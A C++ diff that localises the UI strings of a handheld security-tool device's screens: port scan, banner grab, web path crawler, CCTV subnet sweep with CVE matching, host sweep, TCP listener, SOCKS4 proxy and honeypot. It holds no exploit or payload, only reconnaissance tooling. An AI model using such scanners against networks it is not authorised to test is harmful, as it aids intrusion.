@@ -16,6 +16,7 @@
 // All blocking work runs in RunScreen workers (cancel = Esc). Platform helpers report errors as
 // strings, so nothing here hangs on desktop builds that lack BlueZ, nmcli, ALSA, etc.
 
+#include "i18n.h"
 #include "tool_screens.h"
 
 #include "cap_networks.h"
@@ -143,16 +144,6 @@ using Worker = screen::RunScreen::WorkerFn;
 // Small string / file helpers
 // ---------------------------------------------------------------------------------------------
 
-std::string sfmt(const char* f, ...) __attribute__((format(printf, 1, 2)));
-std::string sfmt(const char* f, ...) {
-    char buf[512];
-    va_list ap;
-    va_start(ap, f);
-    vsnprintf(buf, sizeof(buf), f, ap);
-    va_end(ap);
-    return buf;
-}
-
 std::string trim(const std::string& s) {
     size_t b = 0;
     size_t e = s.size();
@@ -198,8 +189,8 @@ std::string printable(const std::string& in) {
 }
 
 std::string shorten(const std::string& s, size_t n) {
-    if (s.size() <= n) return s;
-    return s.substr(0, n > 1 ? n - 1 : n) + "~";
+    if (i18n::clip(s, n).size() == s.size()) return s;
+    return i18n::clip(s, n > 1 ? n - 1 : n) + "~";
 }
 
 std::string read_text_file(const std::string& path) {
@@ -351,7 +342,7 @@ void nav_info(VM& vm, const std::string& text) {
 // ---------------------------------------------------------------------------------------------
 
 Screen make_options(VM& vm, AssetManager& assets, const std::string& title, std::vector<MenuEntry> entries) {
-    if (entries.empty()) entries.push_back({"(empty)", [&vm]() { vm.go_back(); }});
+    if (entries.empty()) entries.push_back({tr("(empty)"), [&vm]() { vm.go_back(); }});
     return std::make_unique<screen::OptionsListScreen>(vm, assets, title, std::move(entries));
 }
 
@@ -396,12 +387,12 @@ Screen ask_net_caps(VM& vm, AssetManager& assets, ToolId id, const std::string& 
                                                    platform::sandbox_root_copy_text());
     }
     if (!platform::sudo_available()) {
-        return make_info(vm, assets, "Administrator",
+        return make_info(vm, assets, tr("Administrator"),
                          "This tool needs raw network access. sudo is not installed, so the password prompt cannot run.");
     }
     return make_prompt(
-        vm, assets, "Enter password",
-        "Type your device administrator password, then press Enter. It is not saved.", "",
+        vm, assets, tr("Enter password"),
+        tr("Type your device administrator password, then press Enter. It is not saved."), "",
         [&vm, id, param](const std::string& pw) {
             std::string err;
             if (!platform::grant_net_helpers(pw, err)) {
@@ -426,9 +417,9 @@ Screen require_root_session(VM& vm, AssetManager& assets, ToolId id, const std::
 // BLE tools need the adapter powered. Offer a one-tap enable, then reopen the tool.
 Screen require_ble_radio(VM& vm, AssetManager& assets, ToolId id, const std::string& param) {
     if (platform::ble_power_is_on()) return {};
-    return make_options(vm, assets, "Bluetooth is off",
-                        {{"This tool needs Bluetooth enabled.", {}},
-                         {"Turn Bluetooth on", [&vm, id, param]() {
+    return make_options(vm, assets, tr("Bluetooth is off"),
+                        {{tr("This tool needs Bluetooth enabled."), {}},
+                         {tr("Turn Bluetooth on"), [&vm, id, param]() {
                               std::string err;
                               if (!platform::ble_power_on(err) || !platform::ble_power_is_on()) {
                                   nav_info(vm, err.empty() ? "Could not enable Bluetooth" : err);
@@ -852,7 +843,7 @@ std::vector<uint16_t> parse_port_list(const std::string& spec) {
 
 Screen make_port_scan(VM& vm, AssetManager& assets, const std::string& arg) {
     auto scr = std::make_unique<screen::WardriveScreen>(
-        vm, assets, "Port Scan", "Port",
+        vm, assets, tr("Port Scan"), N_("Port"),
         [arg](Cancel& cancel, const screen::WardriveScreen::RowsFn& set_rows,
               const screen::WardriveScreen::StatusFn& status) {
             const auto toks = split_ws(arg);
@@ -865,11 +856,11 @@ Screen make_port_scan(VM& vm, AssetManager& assets, const std::string& arg) {
                 status("no valid ports");
                 return;
             }
-            status(sfmt("scanning %s (%zu ports)", toks[0].c_str(), ports.size()));
+            status(sfmt(tr("scanning %s (%zu ports)"), toks[0].c_str(), ports.size()));
             std::vector<screen::WardriveRow> rows;
             int open = 0;
             for (size_t i = 0; i < ports.size() && !cancel; ++i) {
-                status(sfmt("port %u  (%zu/%zu)", ports[i], i + 1, ports.size()));
+                status(sfmt(tr("port %u  (%zu/%zu)"), ports[i], i + 1, ports.size()));
                 const auto r = platform::tcp_probe(toks[0], ports[i], 400, false);
                 if (r.open) {
                     ++open;
@@ -878,7 +869,7 @@ Screen make_port_scan(VM& vm, AssetManager& assets, const std::string& arg) {
                     row.name = std::to_string(ports[i]);
                     row.channel = std::to_string(ports[i]);
                     row.mark = "OPEN";
-                    row.details = {{"Port", std::to_string(ports[i])}, {"Host", toks[0]}};
+                    row.details = {{N_("Port"), std::to_string(ports[i])}, {N_("Host"), toks[0]}};
                     rows.push_back(std::move(row));
                     set_rows(rows);
                 } else if (i == 0 && !r.error.empty() && r.error.find("resolve") != std::string::npos) {
@@ -886,10 +877,10 @@ Screen make_port_scan(VM& vm, AssetManager& assets, const std::string& arg) {
                     return;
                 }
             }
-            status(sfmt("done: %d open", open));
+            status(sfmt(tr("done: %d open"), open));
         });
     scr->set_show_rssi(false);
-    scr->set_column_headers("Port", "", "State");
+    scr->set_column_headers(N_("Port"), "", N_("State"));
     return scr;
 }
 
@@ -1007,7 +998,7 @@ Worker ping_worker(std::string arg) {
     if (!valid_host(host)) {
         return [](Cancel&, const Log& log, const Status&) { log("invalid host"); };
     }
-    return shell_worker("pinging " + host, "timeout 15 ping -n -c 4 -W 2 " + host);
+    return shell_worker(sfmt(tr("pinging %s"), host.c_str()), "timeout 15 ping -n -c 4 -W 2 " + host);
 }
 
 Worker trace_worker(std::string arg) {
@@ -1018,7 +1009,7 @@ Worker trace_worker(std::string arg) {
     const std::string cmd = "if command -v traceroute >/dev/null 2>&1; then timeout 45 traceroute -n -w 1 -q 1 -m 15 " + host +
                             "; elif command -v tracepath >/dev/null 2>&1; then timeout 45 tracepath -n -m 15 " + host +
                             "; else echo 'traceroute/tracepath not installed'; fi";
-    return shell_worker("tracing " + host, cmd);
+    return shell_worker(sfmt(tr("tracing %s"), host.c_str()), cmd);
 }
 
 Worker dig_worker(std::string arg) {
@@ -1048,7 +1039,7 @@ Worker dig_worker(std::string arg) {
             }
             tname = u;
         }
-        status("querying " + toks[0]);
+        status(sfmt(tr("querying %s"), toks[0].c_str()));
         std::vector<platform::DnsAnswer> answers;
         std::string err;
         if (!platform::dns_query(toks[0], type, resolver, answers, err)) {
@@ -1087,18 +1078,18 @@ Screen make_net_toolkit(VM& vm, AssetManager& assets, const Stage& st) {
     const ToolId id = ToolId::NetToolkit;
     if (st.name.empty()) {
         std::vector<MenuEntry> e;
-        e.push_back(stage_entry(vm, id, "Help", "help"));
-        e.push_back(stage_entry(vm, id, "Port Scan", "ask_scan"));
-        e.push_back(stage_entry(vm, id, "Banner Grab", "ask_banner"));
+        e.push_back(stage_entry(vm, id, tr("Help"), "help"));
+        e.push_back(stage_entry(vm, id, tr("Port Scan"), "ask_scan"));
+        e.push_back(stage_entry(vm, id, tr("Banner Grab"), "ask_banner"));
         e.push_back(stage_entry(vm, id, "Ping", "ask_ping"));
         e.push_back(stage_entry(vm, id, "Dig", "ask_dig"));
-        e.push_back(stage_entry(vm, id, "Trace", "ask_trace"));
+        e.push_back(stage_entry(vm, id, tr("Trace"), "ask_trace"));
         e.push_back(stage_entry(vm, id, "Curl-lite", "ask_curl"));
-        return make_options(vm, assets, "Net Toolkit", std::move(e));
+        return make_options(vm, assets, tr("Net Toolkit"), std::move(e));
     }
     if (st.name == "help") {
-        return make_info(vm, assets, "Net Toolkit Help",
-                         "Everyday STA network tools.\n"
+        return make_info(vm, assets, tr("Net Toolkit Help"),
+                         tr("Everyday STA network tools.\n"
                          "Join WiFi first when prompted.\n"
                          "\n"
                          "Port Scan / Banner / Ping\n"
@@ -1106,23 +1097,23 @@ Screen make_net_toolkit(VM& vm, AssetManager& assets, const Stage& st) {
                          "Curl-lite: GET headers + body\n"
                          "Trace: traceroute hops\n"
                          "\n"
-                         "Not full nmap/dig. Lab use.");
+                         "Not full nmap/dig. Lab use."));
     }
     if (st.name == "ask_scan")
-        return ask_then(vm, assets, id, "Port Scan", "host [ports: 22,80 or 1-1024]", "", "scan");
-    if (st.name == "ask_banner") return ask_then(vm, assets, id, "Banner Grab", "host port", "", "banner");
-    if (st.name == "ask_ping") return ask_then(vm, assets, id, "Ping", "host or IP", "", "ping");
+        return ask_then(vm, assets, id, tr("Port Scan"), tr("host [ports: 22,80 or 1-1024]"), "", "scan");
+    if (st.name == "ask_banner") return ask_then(vm, assets, id, tr("Banner Grab"), tr("host port"), "", "banner");
+    if (st.name == "ask_ping") return ask_then(vm, assets, id, "Ping", tr("host or IP"), "", "ping");
     if (st.name == "ask_dig")
-        return ask_then(vm, assets, id, "Dig", "name [A|AAAA|MX|TXT|CNAME] [resolver]", "", "dig");
-    if (st.name == "ask_trace") return ask_then(vm, assets, id, "Trace", "host or IP", "", "trace");
+        return ask_then(vm, assets, id, "Dig", tr("name [A|AAAA|MX|TXT|CNAME] [resolver]"), "", "dig");
+    if (st.name == "ask_trace") return ask_then(vm, assets, id, tr("Trace"), tr("host or IP"), "", "trace");
     if (st.name == "ask_curl") return ask_then(vm, assets, id, "Curl-lite", "URL", "http://", "curl");
     if (st.name == "scan") return make_port_scan(vm, assets, st.arg);
-    if (st.name == "banner") return make_run(vm, assets, "Banner Grab", banner_worker(st.arg));
+    if (st.name == "banner") return make_run(vm, assets, tr("Banner Grab"), banner_worker(st.arg));
     if (st.name == "ping") return make_run(vm, assets, "Ping", ping_worker(st.arg));
     if (st.name == "dig") return make_run(vm, assets, "Dig", dig_worker(st.arg));
-    if (st.name == "trace") return make_run(vm, assets, "Trace", trace_worker(st.arg));
+    if (st.name == "trace") return make_run(vm, assets, tr("Trace"), trace_worker(st.arg));
     if (st.name == "curl") return make_run(vm, assets, "Curl-lite", curl_worker(st.arg));
-    return make_info(vm, assets, "Net Toolkit", "Unknown step");
+    return make_info(vm, assets, tr("Net Toolkit"), "Unknown step");
 }
 
 // ---------------------------------------------------------------------------------------------
@@ -1132,16 +1123,16 @@ Screen make_net_toolkit(VM& vm, AssetManager& assets, const Stage& st) {
 Screen make_web_crawler(VM& vm, AssetManager& assets, const Stage& st) {
     const ToolId id = ToolId::WebCrawler;
     if (st.name.empty())
-        return ask_then(vm, assets, id, "Web Crawler", "IP/host[:port] or URL", "http://", "run");
+        return ask_then(vm, assets, id, tr("Web Crawler"), tr("IP/host[:port] or URL"), "http://", "run");
     if (st.name == "run") {
         const std::string base = st.arg;
         auto scr = std::make_unique<screen::WardriveScreen>(
-            vm, assets, "Web Crawler", "Path",
+            vm, assets, tr("Web Crawler"), N_("Path"),
             [base](Cancel& cancel, const screen::WardriveScreen::RowsFn& set_rows,
                    const screen::WardriveScreen::StatusFn& status) {
                 auto paths = platform::read_path_list(tools::config_file("crawler_wordlist.txt"));
                 if (paths.empty()) paths = platform::default_crawler_paths();
-                status("crawling " + std::to_string(paths.size()) + " path(s)");
+                status(sfmt(trn("crawling %zu path", "crawling %zu paths", paths.size()), paths.size()));
                 std::vector<screen::WardriveRow> rows;
                 const auto r = platform::web_crawl(
                     base, paths,
@@ -1156,18 +1147,18 @@ Screen make_web_crawler(VM& vm, AssetManager& assets, const Stage& st) {
                         row.key = path;
                         row.name = path;
                         row.mark = code;
-                        row.details = {{"Path", path}, {"Status", code}, {"URL", base + path}};
+                        row.details = {{N_("Path"), path}, {N_("Status"), code}, {"URL", base + path}};
                         rows.push_back(std::move(row));
                         set_rows(rows);
                     },
                     [&]() { return cancel.load(); });
-                status(sfmt("tried %d  hits %d", r.tried, r.hits));
+                status(sfmt(tr("tried %d  hits %d"), r.tried, r.hits));
             });
         scr->set_show_channel(false);
         scr->set_show_rssi(false);
         return scr;
     }
-    return make_info(vm, assets, "Web Crawler", "Unknown step");
+    return make_info(vm, assets, tr("Web Crawler"), "Unknown step");
 }
 
 Screen make_cctv(VM& vm, AssetManager& assets, const Stage& st) {
@@ -1176,12 +1167,12 @@ Screen make_cctv(VM& vm, AssetManager& assets, const Stage& st) {
         std::string err;
         const auto iface = platform::default_route_iface(err);
         const std::string seed = !iface.gateway.empty() ? iface.gateway : iface.ipv4;
-        return ask_then(vm, assets, id, "CCTV Scan", "seed IP (sweeps its /24)", seed, "run");
+        return ask_then(vm, assets, id, tr("CCTV Scan"), tr("seed IP (sweeps its /24)"), seed, "run");
     }
     if (st.name == "run") {
         const std::string seed = st.arg;
         auto scr = std::make_unique<screen::WardriveScreen>(
-            vm, assets, "CCTV Scan", "IP",
+            vm, assets, tr("CCTV Scan"), "IP",
             [seed, cve = cve_data(assets), cve_cache = std::map<std::string, int>{}](
                 Cancel& cancel, const screen::WardriveScreen::RowsFn& set_rows,
                 const screen::WardriveScreen::StatusFn& status) mutable {
@@ -1196,7 +1187,7 @@ Screen make_cctv(VM& vm, AssetManager& assets, const Stage& st) {
                 };
                 auto paths = platform::read_path_list(tools::config_file("cctv_paths.txt"));
                 if (paths.empty()) paths = platform::default_cctv_paths();
-                status("sweeping " + seed + "/24");
+                status(sfmt(tr("sweeping %s"), (seed + "/24").c_str()));
                 std::vector<screen::WardriveRow> rows;
                 const auto r = platform::http_sweep(
                     seed, paths,
@@ -1219,15 +1210,15 @@ Screen make_cctv(VM& vm, AssetManager& assets, const Stage& st) {
                         row.name = ip;
                         row.mark = camera ? "CAMERA" : "HTTP";
                         row.details = {{"IP", ip},
-                                       {"Status", http_status},
-                                       {"Server", server.empty() ? "-" : server},
+                                       {N_("Status"), http_status},
+                                       {N_("Server"), server.empty() ? "-" : server},
                                        {"CVE", cve_for(server)},
-                                       {"Seed", seed}};
+                                       {N_("Seed"), seed}};
                         rows.push_back(std::move(row));
                         set_rows(rows);
                     },
                     [&]() { return cancel.load(); });
-                status(sfmt("tried %d  hosts %d", r.tried, r.hits));
+                status(sfmt(tr("tried %d  hosts %d"), r.tried, r.hits));
             });
         auto* raw = scr.get();
         scr->set_row_menu([&vm, raw](const screen::WardriveRow& row)
@@ -1238,10 +1229,11 @@ Screen make_cctv(VM& vm, AssetManager& assets, const Stage& st) {
                 else if (kv.first == "CVE") cve = kv.second;
             }
             std::vector<view::widgets::ContextAction> acts;
-            acts.push_back({"Details", view::ICON_INFO, [raw]() { raw->show_details(); }});
+            acts.push_back({tr("Details"), view::ICON_INFO, [raw]() { raw->show_details(); }});
             const std::string tok = tools::cve_vendor_token(server);
             if (!tok.empty() && cve != "-" && !cve.empty()) {
-                acts.push_back({"CVE findings (" + cve + ")", view::ICON_MAGNIFYING_GLASS,
+                // i18n: max 168 px at 14
+            acts.push_back({sfmt(tr("CVE findings (%s)"), cve.c_str()), view::ICON_MAGNIFYING_GLASS,
                                 [&vm, tok]() { nav(vm, ToolId::PocketCvss, "results", tok); }});
             }
             return acts;
@@ -1250,7 +1242,7 @@ Screen make_cctv(VM& vm, AssetManager& assets, const Stage& st) {
         scr->set_show_rssi(false);
         return scr;
     }
-    return make_info(vm, assets, "CCTV Scan", "Unknown step");
+    return make_info(vm, assets, tr("CCTV Scan"), "Unknown step");
 }
 
 // ---------------------------------------------------------------------------------------------
@@ -1267,7 +1259,7 @@ std::string neigh_mac(const std::string& line) {
 
 Screen make_scan_hosts(VM& vm, AssetManager& assets, const std::string& param) {
     auto scr = std::make_unique<screen::WardriveScreen>(
-        vm, assets, "Scan Hosts", "IP",
+        vm, assets, tr("Scan Hosts"), "IP",
         [param, cve = cve_data(assets), cve_cache = std::map<std::string, int>{}](
             Cancel& cancel, const screen::WardriveScreen::RowsFn& set_rows,
             const screen::WardriveScreen::StatusFn& status) mutable {
@@ -1324,10 +1316,10 @@ Screen make_scan_hosts(VM& vm, AssetManager& assets, const std::string& param) {
                     const std::string vendor = h.mac.empty() ? std::string() : tools::oui::lookup(h.mac).vendor;
                     row.details = {{"IP", h.ip},
                                    {"MAC", h.mac.empty() ? "-" : h.mac},
-                                   {"Vendor", vendor.empty() ? "-" : vendor},
+                                   {N_("Vendor"), vendor.empty() ? "-" : vendor},
                                    {"CVE", cve_for(vendor)},
-                                   {"Iface", pick.name},
-                                   {"Neigh", h.raw.empty() ? "-" : h.raw}};
+                                   {N_("Iface"), pick.name},
+                                   {N_("Neigh"), h.raw.empty() ? "-" : h.raw}};
                     rows.push_back(std::move(row));
                 }
                 std::sort(rows.begin(), rows.end(),
@@ -1336,7 +1328,7 @@ Screen make_scan_hosts(VM& vm, AssetManager& assets, const std::string& param) {
             };
 
             std::string out;
-            status("reading neighbour table");
+            status(N_("reading neighbour table"));
             platform::run_shell("ip neigh show dev " + pick.name + " 2>&1", out);
             for (const auto& l : split_lines(out)) {
                 if (l.empty() || l.find("FAILED") != std::string::npos) continue;
@@ -1381,7 +1373,7 @@ Screen make_scan_hosts(VM& vm, AssetManager& assets, const std::string& param) {
                 std::string cmd = "for ip in";
                 for (size_t j = i; j < std::min(i + kBatch, targets.size()); ++j) cmd += " " + targets[j];
                 cmd += "; do (ping -n -c 1 -W 1 $ip >/dev/null 2>&1 && echo $ip) & done; wait";
-                status(sfmt("sweep %zu/%zu", std::min(i + kBatch, targets.size()), targets.size()));
+                status(sfmt(tr("sweep %zu/%zu"), std::min(i + kBatch, targets.size()), targets.size()));
                 platform::run_shell(cmd, out);
                 for (const auto& l : split_lines(out)) {
                     const std::string tip = trim(l);
@@ -1408,7 +1400,7 @@ Screen make_scan_hosts(VM& vm, AssetManager& assets, const std::string& param) {
                 if (h.mark.empty()) h.mark = "NEIGH";
             }
             publish();
-            status(sfmt("done: %d alive, %zu neighbours", alive, hosts.size()));
+            status(sfmt(tr("done: %d alive, %zu neighbours"), alive, hosts.size()));
         });
     auto* raw = scr.get();
     scr->set_row_menu([&vm, raw](const screen::WardriveRow& row)
@@ -1419,10 +1411,11 @@ Screen make_scan_hosts(VM& vm, AssetManager& assets, const std::string& param) {
             else if (kv.first == "CVE") cve = kv.second;
         }
         std::vector<view::widgets::ContextAction> acts;
-        acts.push_back({"Details", view::ICON_INFO, [raw]() { raw->show_details(); }});
+        acts.push_back({tr("Details"), view::ICON_INFO, [raw]() { raw->show_details(); }});
         const std::string tok = tools::cve_vendor_token(vendor);
         if (!tok.empty() && cve != "-" && !cve.empty()) {
-            acts.push_back({"CVE findings (" + cve + ")", view::ICON_MAGNIFYING_GLASS,
+            // i18n: max 168 px at 14
+            acts.push_back({sfmt(tr("CVE findings (%s)"), cve.c_str()), view::ICON_MAGNIFYING_GLASS,
                             [&vm, tok]() { nav(vm, ToolId::PocketCvss, "results", tok); }});
         }
         return acts;
@@ -1445,18 +1438,18 @@ Worker listen_worker(uint16_t port) {
             status("error");
             return;
         }
-        status(sfmt("listening :%u", port));
+        status(sfmt(tr("listening :%u"), port));
         log(sfmt("listening on 0.0.0.0:%u", port));
         while (!cancel) {
             std::string peer;
             int cfd = accept_poll(lfd, cancel, 250, &peer);
             if (cfd < 0) continue;
             log("peer " + peer);
-            status("connected " + peer);
+            status(sfmt(tr("connected: %s"), peer.c_str()));
             session_loop(cfd, cancel, log, false);
             close_fd(cfd);
             log("closed " + peer);
-            status(sfmt("listening :%u", port));
+            status(sfmt(tr("listening :%u"), port));
         }
         close_fd(lfd);
     };
@@ -1470,7 +1463,7 @@ Worker client_worker(std::string arg, uint16_t def_port, bool telnet) {
             log("usage: host:port");
             return;
         }
-        status(sfmt("connecting %s:%u", host.c_str(), port));
+        status(sfmt(tr("connecting %s:%u"), host.c_str(), port));
         std::string err;
         int fd = connect_tcp(host, port, 5000, cancel, err);
         if (fd < 0) {
@@ -1582,7 +1575,7 @@ Worker socks4_worker(std::string param) {
             return;
         }
         log(sfmt("SOCKS4 on %s:%u", addr.c_str(), port));
-        status(sfmt("listening %s:%u", addr.c_str(), port));
+        status(sfmt(tr("listening %s:%u"), addr.c_str(), port));
 
         struct Conn {
             std::thread th;
@@ -1684,7 +1677,7 @@ Worker honeypot_worker() {
         const int stdout_fd = out_pipe[0];
         ::fcntl(stdout_fd, F_SETFL, ::fcntl(stdout_fd, F_GETFL, 0) | O_NONBLOCK);
 
-        status("starting honeypot");
+        status(N_("starting honeypot"));
         std::string buf;
         bool ok_seen = false;
         while (!cancel) {
@@ -1731,10 +1724,10 @@ Worker honeypot_worker() {
                     continue;
                 }
                 if (line.rfind("listening ", 0) == 0) {
-                    status(line);
+                    status(sfmt(tr("listening %s"), line.c_str() + 10));
                     log(line);
                 } else if (line.rfind("hits ", 0) == 0) {
-                    status(line);
+                    status(sfmt(tr("hits %s"), line.c_str() + 5));
                 } else {
                     log(line);
                 }
@@ -1757,12 +1750,12 @@ Screen make_honeypot(VM& vm, AssetManager& assets, const Stage& st) {
     const ToolId id = ToolId::HoneyPot;
     if (st.name == "help") {
         return make_info(
-            vm, assets, "HoneyPot Help",
-            "Listens on TCP ports 22 (SSH), 23 (Telnet), and 80 (HTTP).\n"
+            vm, assets, tr("HoneyPot Help"),
+            tr("Listens on TCP ports 22 (SSH), 23 (Telnet), and 80 (HTTP).\n"
             "When something connects, it reads a short banner, replies "
             "\"honeypot\", closes the socket, and logs the peer.\n\n"
             "How to use:\n"
-            "1. Open HoneyPot → Start.\n"
+            "1. Open HoneyPot > Start.\n"
             "2. Enter your administrator password once if asked "
             "(grants CAP_NET_BIND_SERVICE on the helper).\n"
             "3. Watch the log for hits. Esc stops.\n\n"
@@ -1772,22 +1765,22 @@ Screen make_honeypot(VM& vm, AssetManager& assets, const Stage& st) {
             "(typically 23 and 80).\n"
             "- This is a detect-only decoy. It does not forward traffic "
             "or store payloads.\n"
-            "- Needs the kvxputerzero-honeypot helper from the package.");
+            "- Needs the kvxputerzero-honeypot helper from the package."));
     }
     if (st.name == "run") {
         if (!platform::honeypot_helper_ready()) return ask_net_caps(vm, assets, id, "run");
-        return make_run(vm, assets, "HoneyPot", honeypot_worker());
+        return make_run(vm, assets, tr("HoneyPot"), honeypot_worker());
     }
     std::vector<MenuEntry> e;
-    e.push_back(stage_entry(vm, id, "Start", "run"));
-    e.push_back(stage_entry(vm, id, "Help", "help"));
-    return make_options(vm, assets, "HoneyPot", std::move(e));
+    e.push_back(stage_entry(vm, id, tr("Start"), "run"));
+    e.push_back(stage_entry(vm, id, tr("Help"), "help"));
+    return make_options(vm, assets, tr("HoneyPot"), std::move(e));
 }
 
 Screen make_tcp_tool(VM& vm, AssetManager& assets, ToolId id, const Stage& st) {
-    const char* title = id == ToolId::ListenTcp ? "Listen TCP" : (id == ToolId::Telnet ? "TelNET" : "Client TCP");
+    const char* title = id == ToolId::ListenTcp ? tr("Listen TCP") : (id == ToolId::Telnet ? tr("TelNET") : tr("Client TCP"));
     if (st.name != "run") {
-        const char* hint = id == ToolId::ListenTcp ? "port to listen on" : "host:port";
+        const char* hint = id == ToolId::ListenTcp ? tr("port to listen on") : tr("host:port");
         const std::string initial = id == ToolId::Telnet ? "" : (id == ToolId::ListenTcp ? "4444" : "");
         return ask_then(vm, assets, id, title, hint, initial, "run");
     }
@@ -1825,7 +1818,7 @@ Worker lan_watch_worker() {
             }
             ++polls;
             if (mac.empty()) {
-                status(sfmt("gw %s: no MAC (%d)", gw.c_str(), polls));
+                status(sfmt(tr("gw %s: no MAC (%d)"), gw.c_str(), polls));
             } else {
                 if (last.empty()) {
                     log("gateway MAC " + mac);
@@ -1835,7 +1828,7 @@ Worker lan_watch_worker() {
                     platform::beep(berr);
                 }
                 last = mac;
-                status(sfmt("gw %s %s (%d)", gw.c_str(), mac.c_str(), polls));
+                status(sfmt(tr("gw %s %s (%d)"), gw.c_str(), mac.c_str(), polls));
             }
             sleep_cancel(cancel, 3000);
         }
@@ -1915,14 +1908,14 @@ screen::WardriveScreen::WorkerFn pineap_table_worker() {
             });
             const size_t flagged = rows.size();
             set_rows(std::move(rows));
-            status(sfmt("scan %d: %zu APs, %zu flagged", scans, aps.size(), flagged));
+            status(sfmt(tr("scan %d: %zu APs, %zu flagged"), scans, aps.size(), flagged));
             sleep_cancel(cancel, 3000);
         }
     };
 }
 
 Screen make_pineap_hunter(VM& vm, AssetManager& assets) {
-    return std::make_unique<screen::WardriveScreen>(vm, assets, "PineAP Hunter", "Name", pineap_table_worker());
+    return std::make_unique<screen::WardriveScreen>(vm, assets, tr("PineAP Hunter"), N_("Name"), pineap_table_worker());
 }
 
 struct WifiCache {
@@ -1973,13 +1966,13 @@ Worker wifi_scan_worker(bool open_only) {
         }
         if (shown == 0) log(open_only ? "no open networks" : "no networks");
         log("Esc, then reopen the tool to pick one");
-        status(sfmt("%d found", shown));
+        status(sfmt(tr("%d found"), shown));
     };
 }
 
 Worker wifi_connect_worker(std::string ssid) {
     return [ssid](Cancel&, const Log& log, const Status& status) {
-        status("connecting to " + ssid);
+        status(sfmt(tr("connecting to %s"), ssid.c_str()));
         std::string err;
         // Uses a saved NetworkManager profile when present (no password re-prompt).
         if (platform::wifi_connect_known(ssid, err)) {
@@ -1992,12 +1985,12 @@ Worker wifi_connect_worker(std::string ssid) {
 
 Screen make_open_networks(VM& vm, AssetManager& assets, const Stage& st) {
     const ToolId id = ToolId::OpenNetworks;
-    if (st.name == "connect") return make_run(vm, assets, "Connect", wifi_connect_worker(st.arg));
+    if (st.name == "connect") return make_run(vm, assets, tr("Connect"), wifi_connect_worker(st.arg));
 
     // Live table of open APs only — same chrome as Wi-Fi Connect. Enter opens
     // Connect / Details. No scan-then-reopen step.
     auto scr = std::make_unique<screen::WardriveScreen>(
-        vm, assets, "Open networks", "SSID",
+        vm, assets, tr("Open networks"), "SSID",
         [](Cancel& cancel, const screen::WardriveScreen::RowsFn& set_rows,
            const screen::WardriveScreen::StatusFn& status) {
             struct Seen {
@@ -2058,7 +2051,7 @@ Screen make_open_networks(VM& vm, AssetManager& assets, const Stage& st) {
                 std::vector<screen::WardriveRow> rows;
                 for (const Seen* s : order) rows.push_back(s->row);
                 set_rows(std::move(rows));
-                status(ever ? sfmt("%zu open  %d scans", seen.size(), scans)
+                status(ever ? sfmt(tr("%zu open  %d scans"), seen.size(), scans)
                             : (err.empty() ? "scanning..." : ("Wi-Fi: " + err)));
                 if (!sleep_cancel(cancel, 1500)) break;
             }
@@ -2071,10 +2064,10 @@ Screen make_open_networks(VM& vm, AssetManager& assets, const Stage& st) {
         }
         std::vector<view::widgets::ContextAction> acts;
         if (!ssid.empty()) {
-            acts.push_back({"Connect", view::ICON_CH_WIFI,
+            acts.push_back({tr("Connect"), view::ICON_CH_WIFI,
                             [&vm, id, ssid]() { nav(vm, id, "connect", ssid); }});
         }
-        acts.push_back({"Details", view::ICON_INFO, [raw]() { raw->show_details(); }});
+        acts.push_back({tr("Details"), view::ICON_INFO, [raw]() { raw->show_details(); }});
         acts.push_back(view::favorite_context_action(vm, {}));
         return acts;
     });
@@ -2084,7 +2077,7 @@ Screen make_open_networks(VM& vm, AssetManager& assets, const Stage& st) {
 Screen make_ap_detail(VM& vm, AssetManager& assets, const Stage&) {
     // Live AP table; Enter expands the detail panel (no options menu / ResultList).
     return std::make_unique<screen::WardriveScreen>(
-        vm, assets, "AP detail", "SSID",
+        vm, assets, tr("AP detail"), "SSID",
         [](Cancel& cancel, const screen::WardriveScreen::RowsFn& set_rows,
            const screen::WardriveScreen::StatusFn& status) {
             struct Seen {
@@ -2146,7 +2139,7 @@ Screen make_ap_detail(VM& vm, AssetManager& assets, const Stage&) {
                 std::vector<screen::WardriveRow> rows;
                 for (const Seen* s : order) rows.push_back(s->row);
                 set_rows(std::move(rows));
-                status(ever ? sfmt("%zu APs  %d scans", seen.size(), scans)
+                status(ever ? sfmt(tr("%zu APs  %d scans"), seen.size(), scans)
                             : (err.empty() ? "scanning..." : ("Wi-Fi: " + err)));
                 if (!sleep_cancel(cancel, 1500)) break;
             }
@@ -2391,7 +2384,7 @@ Worker http_share_worker(std::string root, bool writable, std::string label) {
         log(label + " on :" + std::to_string(listen.port));
         log("root " + root);
         log(writable ? "PUT uploads enabled" : "read-only, dotfiles hidden");
-        status(sfmt("serving :%u", listen.port));
+        status(sfmt(tr("serving :%u"), listen.port));
         int served = 0;
         int lfd = listen.fd;
         while (!cancel) {
@@ -2400,7 +2393,7 @@ Worker http_share_worker(std::string root, bool writable, std::string label) {
             if (cfd < 0) continue;
             http_handle(cfd, root, writable, cancel, log, peer);
             ::close(cfd);
-            status(sfmt("serving :%u (%d req)", listen.port, ++served));
+            status(sfmt(tr("serving :%u (%d req)"), listen.port, ++served));
         }
         close_fd(lfd);
     };
@@ -2422,13 +2415,13 @@ Screen make_wireguard(VM& vm, AssetManager& assets, const Stage& st) {
     const ToolId id = ToolId::WireGuard;
     const std::string conf = tools::config_file("wg0.conf");
     if (st.name == "help") {
-        return make_info(vm, assets, "WireGuard help",
-                         std::string("# Config\n") + conf +
-                             "\n\nCopy your wg config there (chmod 600).\n"
-                             "Interface name = wg0.\n\n"
-                             "# Notes\n"
-                             "- wg-quick needs root: uses `sudo -n` unless run as root.\n"
-                             "- Needs wireguard-tools installed.");
+        return make_info(vm, assets, tr("WireGuard help"),
+                         sfmt(tr("# Config\n%s\n\n"
+                                 "Copy your wg config there (chmod 600).\n"
+                                 "Interface name = wg0.\n\n"
+                                 "# Notes\n"
+                                 "- wg-quick needs root: uses `sudo -n` unless run as root.\n"
+                                 "- Needs wireguard-tools installed."), conf.c_str()));
     }
     if (st.name == "up" || st.name == "down" || st.name == "status") {
         std::string cmd;
@@ -2437,7 +2430,7 @@ Screen make_wireguard(VM& vm, AssetManager& assets, const Stage& st) {
         } else {
             if (!fs::exists(conf)) {
                 return make_info_card(vm, assets, "WireGuard",
-                                      {{"config", conf}, {"hint", "Copy your wg0.conf there first."}}, "missing",
+                                      {{N_("config"), conf}, {N_("hint"), tr("Copy your wg0.conf there first.")}}, N_("missing"),
                                       view::StatusPillKind::Missing);
             }
             cmd = "timeout 30 " + wg_prefix() + "wg-quick " + st.name + " " + shell_quote(conf);
